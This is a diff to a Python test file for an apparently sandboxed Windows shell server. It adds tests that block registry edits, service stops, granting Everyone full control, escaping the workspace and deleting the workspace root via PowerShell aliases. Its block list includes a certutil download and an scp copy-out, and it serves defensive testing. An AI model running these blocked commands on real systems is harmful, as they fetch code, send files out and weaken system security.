@@ -42,6 +42,9 @@ def test_shell_server_blocks_indirect_execution_and_network_channels():
         "scp.exe file host:/tmp/file",
         "certutil -urlcache -split -f https://example.test/file out.exe",
         "shutdown /s",
+        r"reg.exe add HKCU\Software\Austere /v x /d y",
+        "sc.exe stop Spooler",
+        r"icacls.exe C:\work /grant Everyone:F",
     ]
     for command in blocked_vectors:
         try:
@@ -90,6 +93,16 @@ def test_shell_server_allows_slash_style_cmd_options():
     shell_server._check_paths("dir /s", [r"C:\work"])
 
 
+def test_shell_server_rejects_windows_root_relative_paths():
+    for command in ("Get-ChildItem /Windows", "Get-Content /Users"):
+        try:
+            shell_server._check_paths(command, [r"C:\work"])
+        except ValueError as exc:
+            assert "outside allowed workspace" in str(exc)
+        else:
+            raise AssertionError(f"expected root-relative path to be rejected: {command}")
+
+
 def test_shell_server_rejects_workspace_root_deletion():
     try:
         shell_server._check_remove_targets(r"rmdir C:\work", [r"C:\work"])
@@ -97,3 +110,13 @@ def test_shell_server_rejects_workspace_root_deletion():
         assert "workspace root" in str(exc)
     else:
         raise AssertionError("expected workspace root deletion to be rejected")
+
+
+def test_shell_server_rejects_workspace_root_deletion_via_powershell_aliases():
+    for command in (r"ri C:\work", r"Microsoft.PowerShell.Management\Remove-Item C:\work"):
+        try:
+            shell_server._check_remove_targets(command, [r"C:\work"])
+        except ValueError as exc:
+            assert "workspace root" in str(exc)
+        else:
+            raise AssertionError(f"expected workspace root deletion to be rejected: {command}")
